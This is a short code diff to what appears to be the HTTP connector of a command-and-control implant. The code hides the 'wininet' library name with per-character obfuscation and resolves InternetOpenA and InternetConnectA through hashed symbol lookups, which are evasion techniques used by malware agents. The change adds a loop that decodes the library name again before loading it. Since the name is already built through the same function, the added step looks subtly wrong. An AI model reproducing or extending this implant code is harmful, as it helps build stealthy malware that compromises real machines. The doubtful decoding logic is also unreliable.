@@ -73,7 +73,11 @@ ConnectorHTTP::ConnectorHTTP()
 	wininet_c[10] = HdChrA('l');
 	wininet_c[11] = HdChrA(0);
 
-	HMODULE hWininetModule = this->functions->LoadLibraryA(wininet_c);
+	/* decode: wininet_c is built with HdChrA, so it still holds ciphertext */
+for (int i = 0; i < 12; i++)
+	wininet_c[i] = HdChrA(wininet_c[i]);
+
+HMODULE hWininetModule = this->functions->LoadLibraryA(wininet_c);
 	if (hWininetModule) {
 		this->functions->InternetOpenA              = (decltype(InternetOpenA)*)              GetSymbolAddress(hWininetModule, HASH_FUNC_INTERNETOPENA);
 		this->functions->InternetConnectA           = (decltype(InternetConnectA)*)           GetSymbolAddress(hWininetModule, HASH_FUNC_INTERNETCONNECTA);
